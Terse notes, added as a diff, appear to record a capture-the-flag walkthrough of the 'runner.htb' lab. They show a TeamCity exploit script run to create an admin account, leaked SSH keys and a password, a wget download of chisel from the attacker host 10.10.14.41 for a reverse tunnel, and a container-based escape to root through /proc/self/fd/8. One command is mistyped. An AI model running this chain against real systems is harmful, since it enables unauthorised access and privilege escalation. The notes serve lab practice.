@@ -1,0 +1,25 @@
+runner.htb, teamcity.runner.htb
+Build version 2023.05.3
+$ python 51884.py -u http://teamcity.runner.htb
+Username: city_adminPjVF
+Password: Main_password!!**
+--> backup file
+/.../projects/AllProjects/pluginData/ssh_keys
+User Management > Users
+matthew:piper123
+$ chnmod 600 + id_rsa
+$ ssh -i id_rsa john@10.10.11.13
+netstat --> 9000, Portforwarding
+
+john$ mkdir kevgo && cd kevgo && wget http://10.10.14.41:80/chisel && chmod 744 chisel && ./chisel client 10.10.14.41:5555 R:9000:127.0.0.1:9000
+$ chisel server -port 5555 --reverse
+login:matthew
+(Create new Volume)
+New Container
+docker.io: teamcity:latest
+Command & logging: Workdir: /proc/self/fd/8
+
+Execute:
+Command: /bin/bash
+User: root
+OpenConsole
